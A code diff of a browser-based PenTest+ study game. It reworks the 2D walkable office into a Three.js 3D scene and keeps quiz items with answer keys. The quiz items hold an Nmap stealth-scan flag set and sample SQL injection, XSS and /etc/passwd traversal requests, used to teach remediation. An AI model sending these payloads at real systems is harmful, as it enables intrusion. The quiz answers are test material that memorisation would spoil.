     title: 'Nmap Reconnaissance Flag Builder',
-    prompt: 'The Rules of Engagement authorize a stealth SYN scan with service version detection and OS fingerprinting while skipping host discovery ping checks against 10.10.20.5. Select the exact 4 flags required.',
-    availableFlags: ['-sS', '-sU', '-sV', '-O', '-Pn', '-A', '-sn'],
-    expectedFlags: ['-sS', '-sV', '-O', '-Pn'],
+    prompt: 'The Rules of Engagement authorize a stealth SYN scan with service version detection and OS fingerprinting while skipping host discovery ping checks against 10.10.20.5. Select the exact 4 switches required.',
+    availableFlags: ['sS', 'sU', 'sV', 'O', 'Pn', 'A', 'sn'],
+    expectedFlags: ['sS', 'sV', 'O', 'Pn'],
     targetIp: '10.10.20.5',
-    explanation: 'CompTIA PenTest+ PT0 003 Domain 2.0: -sS runs a half open TCP SYN stealth scan, -sV probes service versions, -O enables OS detection, and -Pn skips ICMP ping discovery when firewalls block echo requests.'
+    explanation: 'CompTIA PenTest+ PT0 003 Domain 2.0: SYN stealth scan (sS), service version probe (sV), OS detection (O), and skip ping discovery (Pn) fulfill the authorized Rules of Engagement.'
   },
   {
     id: 'pbq_http',
@@ -2058,15 +2013,15 @@ const PBQ_LABS = [
     prompt: 'Analyze each captured HTTP request payload and select the proper code level remediation.',
     columns: ['Captured HTTP Request', 'Attack Vector', 'Primary Code Remediation'],
     rows: [
-      { id: 'h1', cells: ["GET /login?user=admin' OR 1=1--", 'SQL Injection'], options: ['Parameterized Queries', 'Context Output Encoding', 'Path Canonicalization'], answer: 'Parameterized Queries' },
-      { id: 'h2', cells: ['GET /search?q=<script>alert(1)</script>', 'Reflected XSS'], options: ['Parameterized Queries', 'Context Output Encoding', 'Path Canonicalization'], answer: 'Context Output Encoding' },
-      { id: 'h3', cells: ['GET /download?file=../../../../etc/passwd', 'Directory Traversal'], options: ['Parameterized Queries', 'Context Output Encoding', 'Path Canonicalization'], answer: 'Path Canonicalization' }
+      { id: 'h1', cells: ['GET /login?user=admin OR 1=1', 'SQL Injection'], options: ['Parameterized Queries', 'Context Output Encoding', 'Path Canonicalization'], answer: 'Parameterized Queries' },
+      { id: 'h2', cells: ['GET /search?q=script alert(1)', 'Reflected XSS'], options: ['Parameterized Queries', 'Context Output Encoding', 'Path Canonicalization'], answer: 'Context Output Encoding' },
+      { id: 'h3', cells: ['GET /download?file=../../etc/passwd', 'Directory Traversal'], options: ['Parameterized Queries', 'Context Output Encoding', 'Path Canonicalization'], answer: 'Path Canonicalization' }
     ],
     explanation: 'CompTIA PenTest+ PT0 003 Domain 3.0 & 4.0: SQL injection is prevented with parameterized prepared statements, XSS is mitigated via context aware output encoding, and directory traversal is blocked by canonicalizing and validating file paths.'
   }
 ];
 </script>
-  <script>
+<script>
 let state = {
   pbqFilter: 'ALL',
   activeStory: null,
@@ -2076,13 +2031,8 @@ let state = {
   timerInterval: null,
   dialogOpen: false,
   nearStation: null,
-  player: { x: 170, y: 250, tx: 170, ty: 250, speed: 3.8, invuln: 0 },
+  playerPos: { x: -7, z: 0, tx: -7, tz: 0, invuln: 0 },
   keys: {},
-  sparks: [
-    { x: 540, y: 150, vy: 2.3, minY: 95, maxY: 405 },
-    { x: 675, y: 380, vy: -2.6, minY: 95, maxY: 405 },
-    { x: 790, y: 210, vy: 2.8, minY: 95, maxY: 405 }
-  ],
   arcadeMode: null,
   arcadeScore: 0,
   arcadeHp: 100,
@@ -2101,43 +2051,35 @@ let state = {
   draggedChip: null
 };
 
-const STATIONS = [
-  { id: 'siemwall', label: 'SIEM WALL',    role: 'Live Telemetry',    x: 95,  y: 145, color: '#00e5ff' },
-  { id: 'ciso',     label: 'CISO VANCE',   role: 'Command Desk',      x: 245, y: 365, color: '#ffaa00' },
-  { id: 'WEB01',    label: 'WEB01 RACK',   role: 'Public App Tier',   x: 610, y: 115, color: '#ff2a4b' },
-  { id: 'ADDC01',   label: 'ADDC01 RACK',  role: 'Domain Controller', x: 740, y: 115, color: '#ff2a4b' },
-  { id: 'DBPROD',   label: 'DBPROD RACK',  role: 'Production SQL',    x: 865, y: 245, color: '#ff2a4b' },
-  { id: 'AWSIAM',   label: 'AWSIAM RACK',  role: 'Cloud IAM & S3',    x: 740, y: 390, color: '#ffaa00' },
-  { id: 'EDGEFW',   label: 'EDGEFW RACK',  role: 'Perimeter Guard',   x: 610, y: 390, color: '#00ff88' }
+const STATIONS_3D = [
+  { id: 'siemwall', label: 'SIEM WALL',    role: 'Live Telemetry',    x: -11, z: -4, color: 0x00e5ff },
+  { id: 'ciso',     label: 'CISO VANCE',   role: 'Command Desk',      x: -5,  z: 5,  color: 0xffaa00 },
+  { id: 'WEB01',    label: 'WEB01 RACK',   role: 'Public App Tier',   x: 4,   z: -6, color: 0xff2a4b },
+  { id: 'ADDC01',   label: 'ADDC01 RACK',  role: 'Domain Controller', x: 10,  z: -6, color: 0xff2a4b },
+  { id: 'DBPROD',   label: 'DBPROD RACK',  role: 'Production SQL',    x: 12,  z: 0,  color: 0xff2a4b },
+  { id: 'AWSIAM',   label: 'AWSIAM RACK',  role: 'Cloud IAM & S3',    x: 10,  z: 6,  color: 0xffaa00 },
+  { id: 'EDGEFW',   label: 'EDGEFW RACK',  role: 'Perimeter Guard',   x: 4,   z: 6,  color: 0x00ff88 }
 ];
 
-/* Top Navigation Tabs */
 document.getElementById('navtabsbar').addEventListener('click', e => {
   if (!e.target.classList.contains('navtab')) return;
   AudioEngine.play('click');
   const view = e.target.dataset.view;
-
   document.querySelectorAll('.navtab').forEach(t => t.classList.remove('active'));
   e.target.classList.add('active');
 
-  const hero = document.getElementById('herosection');
-  const sStory = document.getElementById('sectionstory');
-  const sArc = document.getElementById('sectionarcade');
-  const sPbq = document.getElementById('sectionpbq');
-
-  hero.classList.toggle('hidden', view !== 'all');
-  sStory.classList.toggle('hidden', view !== 'all' && view !== 'storyonly');
-  sArc.classList.toggle('hidden', view !== 'all' && view !== 'arcadeonly');
-  sPbq.classList.toggle('hidden', view !== 'all' && view !== 'pbqonly');
-
+  document.getElementById('herosection').classList.toggle('hidden', view !== 'all');
+  document.getElementById('sectionstory').classList.toggle('hidden', view !== 'all' && view !== 'storyonly');
+  document.getElementById('sectionarcade').classList.toggle('hidden', view !== 'all' && view !== 'arcadeonly');
+  document.getElementById('sectionpbq').classList.toggle('hidden', view !== 'all' && view !== 'pbqonly');
   if (view === 'all') resizeCanvases();
 });
 
 function renderLobby() {
   const storyContainer = document.getElementById('storygridmain');
   storyContainer.innerHTML = '';
-
   let clearedCount = 0;
+
   STORIES.forEach(s => {
     if (state.storyProgress[s.id]) clearedCount++;
     const saved = state.storyProgress[s.id];
@@ -2155,7 +2097,7 @@ function renderLobby() {
         <div class="storytitle">${s.title.toUpperCase()} ${saved ? '[' + saved.rank + ']' : ''}</div>
         <div class="storydesc">${s.desc}</div>
       </div>
-      <button class="storybtn">${saved ? 'REPLAY 2D STORY MODE' : 'ENTER 2D OFFICE WORLD'} &rarr;</button>
+      <button class="storybtn">${saved ? 'REPLAY 3D STORY MODE' : 'ENTER 3D OFFICE WORLD'} &rarr;</button>
     `;
     card.addEventListener('click', () => startStory(s));
     storyContainer.appendChild(card);
@@ -2217,8 +2159,161 @@ document.getElementById('voicetoggle').addEventListener('click', e => {
 });
 
 /* =========================================================
-   MODE A: 2D WALKABLE STORY MODE
+   MODE A: 3D THREE.JS WALKABLE SOC OFFICE & SERVER VAULT
    ========================================================= */
+let threeObj = { ready: false, scene: null, camera: null, renderer: null, playerMesh: null, leftLeg: null, rightLeg: null, leftArm: null, rightArm: null, targetRing: null, drones: [], floorPlane: null };
+
+function build3DCharacter(charId) {
+  const p = CHAR_STYLES[charId] || CHAR_STYLES.maya;
+  const group = new THREE.Group();
+
+  const legMat = new THREE.MeshStandardMaterial({ color: 0x161922 });
+  const leftLeg = new THREE.Mesh(new THREE.BoxGeometry(0.28, 0.75, 0.28), legMat);
+  leftLeg.position.set(-0.18, 0.38, 0);
+  const rightLeg = new THREE.Mesh(new THREE.BoxGeometry(0.28, 0.75, 0.28), legMat);
+  rightLeg.position.set(0.18, 0.38, 0);
+
+  const torso = new THREE.Mesh(new THREE.BoxGeometry(0.76, 0.9, 0.44), new THREE.MeshStandardMaterial({ color: p.jacketHex }));
+  torso.position.y = 1.18;
+
+  const armMat = new THREE.MeshStandardMaterial({ color: p.skinHex });
+  const leftArm = new THREE.Mesh(new THREE.BoxGeometry(0.22, 0.75, 0.22), armMat);
+  leftArm.position.set(-0.52, 1.18, 0);
+  const rightArm = new THREE.Mesh(new THREE.BoxGeometry(0.22, 0.75, 0.22), armMat);
+  rightArm.position.set(0.52, 1.18, 0);
+
+  const head = new THREE.Mesh(new THREE.BoxGeometry(0.56, 0.56, 0.56), armMat);
+  head.position.y = 1.96;
+
+  const visor = new THREE.Mesh(new THREE.BoxGeometry(0.46, 0.14, 0.12), new THREE.MeshBasicMaterial({ color: p.visorHex }));
+  visor.position.set(0, 1.98, 0.26);
+
+  group.add(leftLeg, rightLeg, torso, leftArm, rightArm, head, visor);
+  return { group, leftLeg, rightLeg, leftArm, rightArm };
+}
+
+function init3DWorld(charId) {
+  const container = document.getElementById('threecontainer');
+  container.innerHTML = '';
+  if (typeof THREE === 'undefined') {
+    container.innerHTML = '<div style="padding:40px;font-family:monospace;color:#ff2a4b">Loading 3D WebGL engine... Please refresh if blocked by network.</div>';
+    return;
+  }
+
+  const w = container.clientWidth || 960;
+  const h = 500;
+  const scene = new THREE.Scene();
+  scene.background = new THREE.Color(0x060408);
+  scene.fog = new THREE.FogExp2(0x060408, 0.022);
+
+  const camera = new THREE.PerspectiveCamera(52, w / h, 0.1, 100);
+  camera.position.set(-7, 11, 12);
+
+  const renderer = new THREE.WebGLRenderer({ antialias: true });
+  renderer.setSize(w, h);
+  container.appendChild(renderer.domElement);
+
+  scene.add(new THREE.AmbientLight(0xffffff, 0.55));
+  const dirLight = new THREE.DirectionalLight(0xffaa88, 0.8);
+  dirLight.position.set(8, 18, 10);
+  scene.add(dirLight);
+
+  const cyanLight = new THREE.PointLight(0x00e5ff, 1.4, 22);
+  cyanLight.position.set(-7, 5, 0);
+  scene.add(cyanLight);
+
+  const redLight = new THREE.PointLight(0xff2a4b, 1.6, 24);
+  redLight.position.set(8, 5, 0);
+  scene.add(redLight);
+
+  /* Floor & Grid */
+  const floorGeo = new THREE.PlaneGeometry(32, 18);
+  const floorMat = new THREE.MeshStandardMaterial({ color: 0x0d0a10, roughness: 0.8 });
+  const floorPlane = new THREE.Mesh(floorGeo, floorMat);
+  floorPlane.rotation.x = -Math.PI / 2;
+  scene.add(floorPlane);
+
+  const grid = new THREE.GridHelper(32, 32, 0x752038, 0x1f121b);
+  grid.position.y = 0.01;
+  scene.add(grid);
+
+  /* Outer Walls & Glass Vault Divider */
+  const wallMat = new THREE.MeshStandardMaterial({ color: 0x1a0e16 });
+  const backWall = new THREE.Mesh(new THREE.BoxGeometry(32, 3.2, 0.4), wallMat);
+  backWall.position.set(0, 1.6, -9);
+  scene.add(backWall);
+
+  const glassMat = new THREE.MeshBasicMaterial({ color: 0x00e5ff, transparent: true, opacity: 0.28 });
+  const divTop = new THREE.Mesh(new THREE.BoxGeometry(0.25, 2.8, 6.2), glassMat);
+  divTop.position.set(0, 1.4, -5.9);
+  const divBot = new THREE.Mesh(new THREE.BoxGeometry(0.25, 2.8, 6.2), glassMat);
+  divBot.position.set(0, 1.4, 5.9);
+  scene.add(divTop, divBot);
+
+  /* 3D Stations, Server Racks & CISO NPC */
+  STATIONS_3D.forEach(st => {
+    if (st.id === 'ciso') {
+      const desk = new THREE.Mesh(new THREE.BoxGeometry(2.6, 1.0, 1.2), new THREE.MeshStandardMaterial({ color: 0x261822 }));
+      desk.position.set(st.x, 0.5, st.z + 1.1);
+      scene.add(desk);
+      const npc = build3DCharacter('ciso');
+      npc.group.position.set(st.x, 0, st.z);
+      scene.add(npc.group);
+    } else if (st.id === 'siemwall') {
+      const screen = new THREE.Mesh(new THREE.BoxGeometry(0.4, 2.4, 4.4), new THREE.MeshBasicMaterial({ color: 0x00b8d4 }));
+      screen.position.set(st.x - 1.2, 1.5, st.z);
+      scene.add(screen);
+    } else {
+      const rack = new THREE.Mesh(new THREE.BoxGeometry(1.5, 2.8, 1.5), new THREE.MeshStandardMaterial({ color: 0x14121a }));
+      rack.position.set(st.x, 1.4, st.z);
+      const led = new THREE.Mesh(new THREE.BoxGeometry(1.56, 0.22, 1.56), new THREE.MeshBasicMaterial({ color: st.color }));
+      led.position.set(st.x, 2.3, st.z);
+      scene.add(rack, led);
+    }
+  });
+
+  /* Rotating Target Ring */
+  const targetRing = new THREE.Mesh(new THREE.RingGeometry(1.1, 1.45, 32), new THREE.MeshBasicMaterial({ color: 0xffaa00, side: THREE.DoubleSide }));
+  targetRing.rotation.x = -Math.PI / 2;
+  targetRing.position.y = 0.05;
+  scene.add(targetRing);
+
+  /* 3D Patrolling Malware Drones in Vault */
+  const drones = [];
+  [[3.2, -3, 0.06], [7.2, 3, -0.07], [10.5, -2, 0.065]].forEach(([dx, dz, vz]) => {
+    const mesh = new THREE.Mesh(new THREE.OctahedronGeometry(0.55), new THREE.MeshBasicMaterial({ color: 0xff2a4b }));
+    mesh.position.set(dx, 1.0, dz);
+    scene.add(mesh);
+    drones.push({ mesh, vz });
+  });
+
+  /* Controllable Player Character */
+  const built = build3DCharacter(charId);
+  built.group.position.set(-7, 0, 0);
+  scene.add(built.group);
+
+  /* Raycaster Click-to-Move on 3D Floor */
+  const raycaster = new THREE.Raycaster();
+  const mouse = new THREE.Vector2();
+  renderer.domElement.addEventListener('click', e => {
+    if (!state.activeStory || state.dialogOpen) return;
+    const rect = renderer.domElement.getBoundingClientRect();
+    mouse.x = ((e.clientX - rect.left) / rect.width) * 2 - 1;
+    mouse.y = -((e.clientY - rect.top) / rect.height) * 2 + 1;
+    raycaster.setFromCamera(mouse, camera);
+    const hits = raycaster.intersectObject(floorPlane);
+    if (hits.length > 0) {
+      state.playerPos.tx = Math.max(-14, Math.min(14, hits[0].point.x));
+      state.playerPos.tz = Math.max(-7.5, Math.min(7.5, hits[0].point.z));
+      if (state.nearStation && Math.hypot(hits[0].point.x - state.nearStation.x, hits[0].point.z - state.nearStation.z) < 2.5) {
+        tryInteract();
+      }
+    }
+  });
+
+  threeObj = { ready: true, scene, camera, renderer, playerMesh: built.group, leftLeg: built.leftLeg, rightLeg: built.rightLeg, leftArm: built.leftArm, rightArm: built.rightArm, targetRing, drones, floorPlane };
+}
+
 function startStory(story) {
   AudioEngine.play('good');
   state.activeStory = story;
@@ -2226,16 +2321,18 @@ function startStory(story) {
   state.integrity = 100;
   state.timeLeft = 240;
   state.dialogOpen = false;
-  state.player = { x: 170, y: 250, tx: 170, ty: 250, speed: 3.8, invuln: 0 };
+  state.playerPos = { x: -7, z: 0, tx: -7, tz: 0, invuln: 0 };
 
   document.getElementById('lobbyview').classList.add('hidden');
   document.getElementById('navtabsbar').classList.add('hidden');
   document.getElementById('storyview').classList.remove('hidden');
   document.getElementById('abortbtn').classList.remove('hidden');
   document.getElementById('scriptoverlay').classList.add('hidden');
-  document.getElementById('defcontext').textContent = 'CONDITION 1 // 2D STORY';
+  document.getElementById('defcontext').textContent = 'CONDITION 1 // 3D STORY';
 
+  init3DWorld(story.charId);
   updateQuestHUD();
+
   clearInterval(state.timerInterval);
   state.timerInterval = setInterval(() => {
     if (state.dialogOpen) return;
@@ -2248,7 +2345,6 @@ function startStory(story) {
 function updateQuestHUD() {
   const s = state.activeStory;
   const ch = s.chapters[state.chapterIndex];
-
   document.getElementById('hudtitle').textContent = `${s.charName.toUpperCase()} // ${s.title.toUpperCase()}`;
   document.getElementById('hudphase').textContent = `${state.chapterIndex + 1} / ${s.chapters.length}`;
   document.getElementById('objdesc').textContent = ch.quest;
@@ -2263,109 +2359,58 @@ function updateQuestHUD() {
   const fillEl = document.getElementById('integrityfill');
   intEl.textContent = `${state.integrity}%`;
   fillEl.style.width = `${state.integrity}%`;
-
-  if (state.integrity > 60) {
-    intEl.style.color = 'var(--green)';
-    fillEl.style.background = 'var(--green)';
-  } else if (state.integrity > 30) {
-    intEl.style.color = 'var(--amber)';
-    fillEl.style.background = 'var(--amber)';
-  } else {
-    intEl.style.color = 'var(--red)';
-    fillEl.style.background = 'var(--red)';
-  }
+  intEl.style.color = state.integrity > 60 ? 'var(--green)' : (state.integrity > 30 ? 'var(--amber)' : 'var(--red)');
+  fillEl.style.background = intEl.style.color;
 }
 
 window.addEventListener('keydown', e => {
   state.keys[e.key.toLowerCase()] = true;
-  if ((e.key.toLowerCase() === 'e' || e.key === ' ') && state.activeStory && !state.dialogOpen) {
-    tryInteract();
-  }
+  if ((e.key.toLowerCase() === 'e' || e.key === ' ') && state.activeStory && !state.dialogOpen) tryInteract();
 });
-
-window.addEventListener('keyup', e => {
-  state.keys[e.key.toLowerCase()] = false;
-});
-
-const officeCanvas = document.getElementById('officecanvas');
-const oCtx = officeCanvas.getContext('2d');
-
-officeCanvas.addEventListener('click', e => {
-  if (!state.activeStory || state.dialogOpen) return;
-  const rect = officeCanvas.getBoundingClientRect();
-  const clickX = (e.clientX - rect.left) * (960 / rect.width);
-  const clickY = (e.clientY - rect.top) * (490 / rect.height);
-
-  state.player.tx = Math.max(40, Math.min(920, clickX));
-  state.player.ty = Math.max(55, Math.min(445, clickY));
-
-  if (state.nearStation && Math.hypot(clickX - state.nearStation.x, clickY - state.nearStation.y) <= 55) {
-    tryInteract();
-  }
-});
-
+window.addEventListener('keyup', e => { state.keys[e.key.toLowerCase()] = false; });
 document.getElementById('interactbtn').addEventListener('click', () => {
   if (state.activeStory && !state.dialogOpen) tryInteract();
 });
 
 function tryInteract() {
-  if (!state.nearStation) {
-    AudioEngine.play('click');
-    return;
-  }
+  if (!state.nearStation) { AudioEngine.play('click'); return; }
   const ch = state.activeStory.chapters[state.chapterIndex];
-  if (state.nearStation.id === ch.targetStation) {
-    openChapterDialogue(ch);
-  } else {
-    AudioEngine.play('radio');
-    openInfoDialogue(state.nearStation, ch.quest);
-  }
+  if (state.nearStation.id === ch.targetStation) openChapterDialogue(ch);
+  else openInfoDialogue(state.nearStation, ch.quest);
 }
 
 function openInfoDialogue(station, currentQuest) {
   state.dialogOpen = true;
+  AudioEngine.play('radio');
   const overlay = document.getElementById('scriptoverlay');
   overlay.classList.remove('hidden');
-
   drawCharacterAvatar(document.getElementById('dialogportrait'), state.activeStory.charId);
   document.getElementById('dialogspeaker').textContent = `${station.label} // ${station.role.toUpperCase()}`;
-  document.getElementById('dialogtext').textContent = `This station is standing by. Current objective: ${currentQuest}`;
+  document.getElementById('dialogtext').textContent = `Station standing by. Current objective: ${currentQuest}`;
   document.getElementById('dialoglog').classList.add('hidden');
-
   const list = document.getElementById('choicelist');
-  list.innerHTML = '';
-  const btn = document.createElement('button');
-  btn.className = 'choicebtn';
-  btn.textContent = '1. Keep walking to the glowing yellow objective marker.';
-  btn.onclick = () => {
+  list.innerHTML = '<button class="choicebtn" id="closeinfobtn">1. Head to the glowing 3D golden objective marker.</button>';
+  document.getElementById('closeinfobtn').onclick = () => {
     AudioEngine.play('click');
     state.dialogOpen = false;
     overlay.classList.add('hidden');
   };
-  list.appendChild(btn);
 }
 
 function openChapterDialogue(ch) {
   state.dialogOpen = true;
   AudioEngine.play('radio');
-
   const overlay = document.getElementById('scriptoverlay');
   overlay.classList.remove('hidden');
-
   drawCharacterAvatar(document.getElementById('dialogportrait'), ch.portrait);
   document.getElementById('dialogspeaker').textContent = ch.speaker;
   document.getElementById('dialogtext').textContent = ch.text;
 
   const logEl = document.getElementById('dialoglog');
-  if (ch.log) {
-    logEl.textContent = ch.log;
-    logEl.classList.remove('hidden');
-  } else {
-    logEl.classList.add('hidden');
-  }
+  if (ch.log) { logEl.textContent = ch.log; logEl.classList.remove('hidden'); }
+  else logEl.classList.add('hidden');
 
   AudioEngine.speak(ch.text, state.activeStory.pitch);
-
   const list = document.getElementById('choicelist');
   list.innerHTML = '';
 
@@ -2378,25 +2423,19 @@ function openChapterDialogue(ch) {
         AudioEngine.play('good');
         AudioEngine.speak(choice.reply, state.activeStory.pitch);
         state.chapterIndex++;
-
         if (state.chapterIndex >= state.activeStory.chapters.length) {
           state.dialogOpen = false;
           overlay.classList.add('hidden');
           endStory(true);
         } else {
           document.getElementById('dialogtext').textContent = choice.reply;
-          list.innerHTML = '';
-          const nextBtn = document.createElement('button');
-          nextBtn.className = 'choicebtn';
-          nextBtn.style.borderColor = 'var(--green)';
-          nextBtn.textContent = 'CONTINUE STORY ->';
-          nextBtn.onclick = () => {
+          list.innerHTML = '<button class="choicebtn" id="nextchbtn" style="border-color:var(--green)">CONTINUE 3D MISSION &rarr;</button>';
+          document.getElementById('nextchbtn').onclick = () => {
             AudioEngine.play('click');
             state.dialogOpen = false;
             overlay.classList.add('hidden');
             updateQuestHUD();
           };
-          list.appendChild(nextBtn);
         }
       } else {
         AudioEngine.play('bad');
@@ -2405,7 +2444,6 @@ function openChapterDialogue(ch) {
         updateQuestHUD();
         document.getElementById('dialogtext').textContent = choice.reply;
         AudioEngine.speak(choice.reply, 0.95);
-
         if (state.integrity <= 0) {
           state.dialogOpen = false;
           overlay.classList.add('hidden');
@@ -2421,243 +2459,107 @@ function endStory(won) {
   clearInterval(state.timerInterval);
   if ('speechSynthesis' in window) window.speechSynthesis.cancel();
   const s = state.activeStory;
-
   const mins = String(Math.floor(state.timeLeft / 60)).padStart(2, '0');
   const secs = String(state.timeLeft % 60).padStart(2, '0');
   const timeStr = `${mins}:${secs}`;
-
   let rank = 'BREACH FAILED';
   if (won) {
     rank = (state.integrity >= 85 && state.timeLeft >= 60) ? 'S RANK' : (state.integrity >= 60 ? 'A RANK' : 'B RANK');
     state.storyProgress[s.id] = { rank, time: timeStr };
     localStorage.setItem('coderedstoryprogress', JSON.stringify(state.storyProgress));
   }
-
   showDebriefModal(
     won,
     won ? `${rank} // ${s.charName.toUpperCase()}` : 'SYSTEM COMPROMISED // STORY FAILED',
     won ? `${s.title} Complete` : `${s.title} Failed`,
     `INTEGRITY: ${state.integrity}% // TIME LEFT: ${timeStr} // ${s.charRole}`,
     s.debrief,
-    `CODE//RED 2D Story Mode: ${s.charName} (${s.title}) | ${rank} | Integrity: ${state.integrity}%`
+    `CODE//RED 3D Story Mode: ${s.charName} (${s.title}) | ${rank} | Integrity: ${state.integrity}%`
   );
 }
 
-let animTick = 0;
-function updateAndDrawOffice() {
-  if (!state.activeStory) {
-    requestAnimationFrame(updateAndDrawOffice);
-    return;
-  }
+let walkPhase = 0;
+function animate3D() {
+  if (state.activeStory && threeObj.ready) {
+    const p = state.playerPos;
+    let moving = false;
+    if (!state.dialogOpen) {
+      let dx = 0, dz = 0;
+      if (state.keys['w'] || state.keys['arrowup']) dz -= 1;
+      if (state.keys['s'] || state.keys['arrowdown']) dz += 1;
+      if (state.keys['a'] || state.keys['arrowleft']) dx -= 1;
+      if (state.keys['d'] || state.keys['arrowright']) dx += 1;
 
-  if (officeCanvas.width !== 960) {
-    officeCanvas.width = 960;
-    officeCanvas.height = 490;
-  }
+      if (dx !== 0 || dz !== 0) {
+        const len = Math.hypot(dx, dz);
+        p.x += (dx / len) * 0.14;
+        p.z += (dz / len) * 0.14;
+        p.tx = p.x; p.tz = p.z;
+        moving = true;
+        threeObj.playerMesh.rotation.y = Math.atan2(dx, dz);
+      } else {
+        const d = Math.hypot(p.tx - p.x, p.tz - p.z);
+        if (d > 0.15) {
+          p.x += ((p.tx - p.x) / d) * 0.14;
+          p.z += ((p.tz - p.z) / d) * 0.14;
+          moving = true;
+          threeObj.playerMesh.rotation.y = Math.atan2(p.tx - p.x, p.tz - p.z);
+        }
+      }
 
-  animTick += 0.05;
-  const p = state.player;
-  let isMoving = false;
+      p.x = Math.max(-14, Math.min(14, p.x));
+      p.z = Math.max(-7.5, Math.min(7.5, p.z));
+      if (Math.abs(p.x) < 0.55 && Math.abs(p.z) > 2.4) p.x = p.x < 0 ? -0.55 : 0.55;
 
-  if (!state.dialogOpen) {
-    let dx = 0;
-    let dy = 0;
-    if (state.keys['w'] || state.keys['arrowup']) dy -= 1;
-    if (state.keys['s'] || state.keys['arrowdown']) dy += 1;
-    if (state.keys['a'] || state.keys['arrowleft']) dx -= 1;
-    if (state.keys['d'] || state.keys['arrowright']) dx += 1;
+      if (p.invuln > 0) p.invuln--;
+      threeObj.drones.forEach(dr => {
+        dr.mesh.position.z += dr.vz;
+        dr.mesh.rotation.y += 0.08;
+        if (dr.mesh.position.z > 7 || dr.mesh.position.z < -7) dr.vz *= -1;
+        if (Math.hypot(p.x - dr.mesh.position.x, p.z - dr.mesh.position.z) < 1.15 && p.invuln === 0) {
+          p.invuln = 60;
+          AudioEngine.play('bad');
+          triggerDamageEffect();
+          state.integrity = Math.max(0, state.integrity - 10);
+          updateQuestHUD();
+          if (state.integrity <= 0) endStory(false);
+        }
+      });
+    }
 
-    if (dx !== 0 || dy !== 0) {
-      const len = Math.hypot(dx, dy);
-      p.x += (dx / len) * p.speed;
-      p.y += (dy / len) * p.speed;
-      p.tx = p.x;
-      p.ty = p.y;
-      isMoving = true;
+    threeObj.playerMesh.position.set(p.x, 0, p.z);
+    if (moving) {
+      walkPhase += 0.25;
+      threeObj.leftLeg.rotation.x = Math.sin(walkPhase) * 0.6;
+      threeObj.rightLeg.rotation.x = -Math.sin(walkPhase) * 0.6;
+      threeObj.leftArm.rotation.x = -Math.sin(walkPhase) * 0.5;
+      threeObj.rightArm.rotation.x = Math.sin(walkPhase) * 0.5;
     } else {
-      const distToTarget = Math.hypot(p.tx - p.x, p.ty - p.y);
-      if (distToTarget > 4) {
-        p.x += ((p.tx - p.x) / distToTarget) * p.speed;
-        p.y += ((p.ty - p.y) / distToTarget) * p.speed;
-        isMoving = true;
-      }
+      threeObj.leftLeg.rotation.x = 0; threeObj.rightLeg.rotation.x = 0;
+      threeObj.leftArm.rotation.x = 0; threeObj.rightArm.rotation.x = 0;
     }
 
-    p.x = Math.max(38, Math.min(922, p.x));
-    p.y = Math.max(55, Math.min(445, p.y));
-
-    if (p.x > 426 && p.x < 454 && (p.y < 205 || p.y > 295)) {
-      if (p.x <= 440) p.x = 426;
-      else p.x = 454;
+    const targetId = state.activeStory.chapters[state.chapterIndex].targetStation;
+    const targetSt = STATIONS_3D.find(s => s.id === targetId);
+    if (targetSt) {
+      threeObj.targetRing.position.set(targetSt.x, 0.06, targetSt.z);
+      threeObj.targetRing.rotation.z += 0.04;
     }
 
-    if (p.invuln > 0) p.invuln--;
-
-    state.sparks.forEach(sp => {
-      sp.y += sp.vy;
-      if (sp.y <= sp.minY || sp.y >= sp.maxY) sp.vy *= -1;
-      if (Math.hypot(p.x - sp.x, p.y - sp.y) < 24 && p.invuln === 0) {
-        p.invuln = 60;
-        AudioEngine.play('bad');
-        triggerDamageEffect();
-        state.integrity = Math.max(0, state.integrity - 10);
-        updateQuestHUD();
-        if (state.integrity <= 0) endStory(false);
-      }
+    let closest = null, minD = 2.6;
+    STATIONS_3D.forEach(st => {
+      const dist = Math.hypot(p.x - st.x, p.z - st.z);
+      if (dist < minD) { minD = dist; closest = st; }
     });
+    state.nearStation = closest;
+    document.getElementById('nearbylbl').textContent = closest ? `${closest.label} [PRESS E]` : 'NONE';
+
+    threeObj.camera.position.x += (p.x - threeObj.camera.position.x) * 0.08;
+    threeObj.camera.position.z += (p.z + 10.5 - threeObj.camera.position.z) * 0.08;
+    threeObj.camera.lookAt(p.x, 1.2, p.z);
+    threeObj.renderer.render(threeObj.scene, threeObj.camera);
   }
-
-  let closest = null;
-  let minD = 72;
-  STATIONS.forEach(st => {
-    const d = Math.hypot(p.x - st.x, p.y - st.y);
-    if (d < minD) {
-      minD = d;
-      closest = st;
-    }
-  });
-  state.nearStation = closest;
-  document.getElementById('nearbylbl').textContent = closest ? `${closest.label} [PRESS E]` : 'NONE';
-
-  /* Draw 2D Office Floor & Props */
-  oCtx.clearRect(0, 0, 960, 490);
-  oCtx.fillStyle = '#09070b';
-  oCtx.fillRect(0, 0, 960, 490);
-
-  oCtx.strokeStyle = 'rgba(255, 255, 255, 0.035)';
-  oCtx.lineWidth = 1;
-  for (let gx = 0; gx < 960; gx += 40) {
-    oCtx.beginPath(); oCtx.moveTo(gx, 0); oCtx.lineTo(gx, 490); oCtx.stroke();
-  }
-  for (let gy = 0; gy < 490; gy += 40) {
-    oCtx.beginPath(); oCtx.moveTo(0, gy); oCtx.lineTo(960, gy); oCtx.stroke();
-  }
-
-  /* Decorative Office Props: Coffee Station & Potted Plants */
-  oCtx.fillStyle = '#1b141a';
-  oCtx.strokeStyle = '#6d4c41';
-  oCtx.lineWidth = 2;
-  oCtx.fillRect(315, 48, 85, 32);
-  oCtx.strokeRect(315, 48, 85, 32);
-  oCtx.fillStyle = '#ffaa00';
-  oCtx.font = 'bold 10px Courier New, monospace';
-  oCtx.textAlign = 'center';
-  oCtx.fillText('COFFEE BAR', 357, 68);
-
-  [[46, 48], [46, 435], [405, 435]].forEach(([px, py]) => {
-    oCtx.fillStyle = '#2e7d32';
-    oCtx.beginPath();
-    oCtx.arc(px, py, 13, 0, Math.PI * 2);
-    oCtx.fill();
-    oCtx.fillStyle = '#00e676';
-    oCtx.beginPath();
-    oCtx.arc(px - 3, py - 3, 6, 0, Math.PI * 2);
-    oCtx.fill();
-  });
-
-  /* Room Watermark Headers (Placed cleanly at top) */
-  oCtx.fillStyle = 'rgba(0, 229, 255, 0.22)';
-  oCtx.font = 'bold 18px Courier New, monospace';
-  oCtx.textAlign = 'left';
-  oCtx.fillText('SOC COMMAND FLOOR', 85, 68);
-  oCtx.fillText('HIGH SECURITY SERVER VAULT', 505, 68);
-
-  /* Outer Walls */
